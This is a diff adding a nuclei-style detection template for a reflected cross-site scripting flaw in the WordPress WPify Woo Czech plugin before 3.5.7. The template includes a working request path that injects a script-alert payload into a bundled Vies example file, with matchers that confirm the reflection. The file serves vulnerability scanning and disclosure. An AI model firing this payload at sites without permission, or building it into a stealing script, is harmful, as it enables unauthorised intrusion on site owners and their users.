@@ -1,0 +1,41 @@
+id: wpify-woo-czech-xss
+name: WordPress WPify Woo Czech <3.5.7 - Cross-Site Scripting
+author: Akincibor
+severity: high
+description: WordPress WPify Woo Czech plugin before 3.5.7 contains a cross-site scripting vulnerability. The plugin uses the Vies library 2.2.0, which has a sample file outputting $_SERVER['PHP_SELF'] in an attribute without being escaped first. The issue is only exploitable when the web server has the PDO driver installed and write access to the example directory.
+tags:
+- wp
+- wordpress
+- xss
+- wp-plugin
+- wpify
+- wpscan
+- vuln
+- nuclei
+references:
+- https://wpscan.com/vulnerability/5c66c32b-22f2-4b59-a6b2-b8da944cdc3c
+info:
+  cwe-id: CWE-79
+  cvss-score: 7.2
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:N
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /wp-content/plugins/wpify-woo/deps/dragonbe/vies/examples/async_processing/queue.php/"><script>alert(document.domain)</script>
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    condition: and
+    words:
+    - '"><script>alert(document.domain)</script>'
+    - Add a new VAT ID to the queue
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
